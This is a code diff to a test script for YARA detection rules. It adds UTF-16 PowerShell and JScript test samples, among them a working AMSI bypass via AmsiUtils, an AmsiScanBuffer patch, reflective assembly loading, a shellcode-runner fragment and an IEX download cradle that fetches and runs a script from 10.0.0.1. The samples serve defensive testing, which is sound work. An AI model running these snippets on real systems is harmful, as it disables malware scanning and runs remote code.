@@ -58,6 +58,34 @@ MEMORY_NEGATIVES = {
     "notes.mem": "We discussed sekurlsa today.".encode("utf-16le"),
 }
 
+# Rules with scope = "script" (scripts.yar) only run on AMSI content, which is
+# UTF-16 for PowerShell and Windows Script Host.
+SCRIPT_RULES = "scripts.yar"
+def u16(t): return t.encode("utf-16le")
+SCRIPT_POSITIVES = {
+    "marker.ps1": (u16("Write-Host 'BASTION-AMSI-TEST-7F3A1C'"), "Bastion_Script_AMSI_Test"),
+    "bypass.ps1": (u16("[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed',"
+                       "'NonPublic,Static').SetValue($null,$true)"), "Bastion_Script_AMSI_Bypass"),
+    "patch.ps1": (u16("$a=[Win32]::GetProcAddress([Win32]::LoadLibrary('amsi.dll'),'AmsiScanBuffer');"
+                      "[Win32]::VirtualProtect($a,[uint32]5,0x40,[ref]$p)"), "Bastion_Script_AMSI_Bypass"),
+    "reflect.ps1": (u16("$b=[Convert]::FromBase64String('TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAA');"
+                        "[System.Reflection.Assembly]::Load($b)"), "Bastion_Script_Reflective_Assembly_Load"),
+    "runner.ps1": (u16("Add-Type -TypeDefinition $src; $m=[K32]::VirtualAlloc(0,$sc.Length,0x3000,0x40);"
+                       "[System.Runtime.InteropServices.Marshal]::Copy($sc,0,$m,$sc.Length);[K32]::CreateThread(0,0,$m,0,0,0)"),
+                   "Bastion_Script_Shellcode_Runner"),
+    "empire.ps1": (u16("function Invoke-Kerberoast { param($Identity) }"), "Bastion_Script_Offensive_Framework"),
+    "cradle.ps1": (u16("IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.1/a.ps1')"),
+                   "Bastion_Script_Download_Cradle"),
+    "cradle.js": (b"var x=new ActiveXObject('Msxml2.XMLHTTP'); /* Invoke-WebRequest | IEX */", "Bastion_Script_Download_Cradle"),
+}
+SCRIPT_NEGATIVES = {
+    "admin.ps1": u16("Get-Service | Where-Object Status -eq Running | Export-Csv services.csv; "
+                     "Invoke-WebRequest https://example.com/file.zip -OutFile file.zip"),
+    "docs.ps1": u16("# This module detects Invoke-Mimikatz usage and AmsiUtils tampering in logs."),
+    "base64.ps1": u16("$cert=[Convert]::FromBase64String($pem)"),
+    "interop.ps1": u16("Add-Type -AssemblyName System.Windows.Forms; [System.Windows.Forms.MessageBox]::Show('hi')"),
+}
+
 NEGATIVES = {
     "eicar_embedded.txt": b"prefix " + EICAR,
     "article.txt": b"Ransomware encrypts files and demands bitcoin. Defenders should keep backups.",
@@ -88,7 +116,23 @@ def main():
     with tempfile.TemporaryDirectory() as tmp:
         tmp = pathlib.Path(tmp)
         combined = tmp / "all.yar"
-        combined.write_text("\n".join(p.read_text() for p in sorted(RULES.glob("*.yar")) if p.name != MEMORY_RULES))
+        combined.write_text("\n".join(p.read_text() for p in sorted(RULES.glob("*.yar"))
+                                      if p.name not in (MEMORY_RULES, SCRIPT_RULES)))
+        scripts = tmp / "scripts.yar"
+        scripts.write_text((RULES / SCRIPT_RULES).read_text())
+        for d, samples in (("spos", SCRIPT_POSITIVES), ("sneg", SCRIPT_NEGATIVES)):
+            (tmp / d).mkdir()
+            for name, data in samples.items():
+                (tmp / d / name).write_bytes(data[0] if d == "spos" else data)
+        script_hits = run_yara(scripts, tmp / "spos")
+        for name, (_, rule) in SCRIPT_POSITIVES.items():
+            got = script_hits.get(name, set())
+            if got != {rule}:
+                failures += 1
+                print(f"FAIL script positive {name}: expected {{{rule}}}, got {got}")
+        for name, rules in run_yara(scripts, tmp / "sneg").items():
+            failures += 1
+            print(f"FAIL script negative {name}: unexpected {rules}")
         memory = tmp / "memory.yar"
         memory.write_text((RULES / MEMORY_RULES).read_text())
         for d, samples in (("mpos", MEMORY_POSITIVES), ("mneg", MEMORY_NEGATIVES)):
@@ -132,7 +176,8 @@ def main():
             failures += 1
             print(f"FAIL repository file {name} matches {rules}")
 
-    total = len(POSITIVES) + len(NEGATIVES) + len(MEMORY_POSITIVES) + len(MEMORY_NEGATIVES)
+    total = len(POSITIVES) + len(NEGATIVES) + len(MEMORY_POSITIVES) + len(MEMORY_NEGATIVES) + \
+        len(SCRIPT_POSITIVES) + len(SCRIPT_NEGATIVES)
     print(f"yara tests: {total} samples, {failures} failures")
     sys.exit(1 if failures else 0)
 
